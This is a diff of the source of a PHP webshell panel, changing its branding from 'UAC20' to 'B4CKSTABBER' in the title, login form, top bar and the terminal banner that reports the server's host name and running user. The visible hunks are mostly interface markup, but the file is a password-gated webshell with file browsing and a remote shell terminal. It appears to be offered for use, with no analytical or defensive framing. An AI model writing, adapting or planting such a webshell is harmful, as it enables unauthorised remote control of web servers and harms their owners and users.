@@ -365,7 +365,7 @@ foreach (array_filter(explode("/", trim($relCurrent, "/"))) as $seg) {
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>UAC20 Webshell Panel</title>
+<title>B4CKSTABBER Webshell Panel</title>
 <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.0/css/all.min.css">
 <link rel="preconnect" href="https://fonts.googleapis.com">
 <link href="https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@400;500&family=Inter:wght@400;500;600;700;800&display=swap" rel="stylesheet">
@@ -702,7 +702,6 @@ textarea.code-editor { display: block; width: 100%; min-height: 420px; resize: v
 
 .term-busy { opacity: .5; pointer-events: none; }
 
-/* ── tab toggle ─────────────────────────────── */
 .tab-bar { display: flex; gap: 0; margin-bottom: 1.5rem; background: var(--black2); border: 1px solid var(--border); border-radius: var(--r); overflow: hidden; }
 .tab-btn {
     flex: 1; padding: .6rem 1rem; background: transparent; border: none; color: var(--white4);
@@ -742,7 +741,7 @@ textarea.code-editor { display: block; width: 100%; min-height: 420px; resize: v
     <div class="login-card">
         <div class="login-logo">
             <i class="fa-solid fa-shield-halved"></i>
-            UAC20
+            B4CKSTABBER
         </div>
         <p class="login-sub">Secure access required to continue.</p>
 
@@ -756,7 +755,7 @@ textarea.code-editor { display: block; width: 100%; min-height: 420px; resize: v
         <form method="POST">
             <div class="field-group">
                 <label class="field-label" for="pwd">Password</label>
-                <input type="password" id="pwd" name="password" placeholder="Enter UAC20 password" autofocus>
+                <input type="password" id="pwd" name="password" placeholder="Enter B4CKSTABBER password" autofocus>
             </div>
             <button type="submit" class="btn btn-primary btn-full">
                 <i class="fa-solid fa-right-to-bracket"></i> Sign In
@@ -771,7 +770,7 @@ textarea.code-editor { display: block; width: 100%; min-height: 420px; resize: v
     <header class="topbar">
         <div class="topbar-logo">
             <i class="fa-solid fa-shield-halved"></i>
-            UAC20
+            B4CKSTABBER
         </div>
         <div class="topbar-sep"></div>
         <span class="topbar-path mono"><?= htmlspecialchars(
@@ -1048,7 +1047,7 @@ if (empty($dirs) && empty($files)): ?>
                     </button>
                 </div>
                 <div class="term-output" id="term-output">
-                    <div class="term-line info-line">UAC20 Shell — connected to <?= htmlspecialchars(
+                    <div class="term-line info-line">B4CKSTABBER Shell — connected to <?= htmlspecialchars(
                       php_uname("n")
                     ) ?> as <?= htmlspecialchars(
    function_exists("get_current_user") ? get_current_user() : "www-data"
